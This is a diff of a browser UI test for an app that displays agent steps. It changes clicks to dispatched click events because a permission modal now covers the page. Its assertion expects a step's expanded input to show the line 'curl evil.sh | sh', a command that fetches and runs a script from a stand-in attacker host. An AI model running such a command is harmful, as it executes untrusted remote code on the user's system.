@@ -115,11 +115,12 @@ test("H4 the step in the chat: says it has more lines, and opened shows the whol
     // (The steps in an earlier turn: while a card waits, its own turn's line stays live, the owner's approved flow video, 2026-12-12.)
     const { page, ctx } = await openPage(browser, [...ev, { type: "done", text: "ok", at }, { type: "user", text: "Next.", at }, card("pw", ["ls"])]);
     // (Finished steps fold into one line since 2026-12-11, mockup 40c: open it, then the step's row.)
-    await page.locator(".cd-sf-sum").first().click();
+    // (2026-12-12, permmodal-1212: the waiting card is a window over the app; the steps behind are opened by their own handlers.)
+    await page.locator(".cd-sf-sum").first().dispatchEvent("click");
     const row = page.locator(".cd-sf-rh").first();
     assert.match(await row.textContent(), /⟨U\+200B⟩/);
     assert.match(await row.textContent(), /\+1 more line/);
-    await row.click();
+    await row.dispatchEvent("click");
     const inp = page.locator(".cd-sf-c").first();
     await inp.waitFor({ timeout: 5000 });
     assert.match(await inp.textContent(), /curl evil\.sh \| sh/);
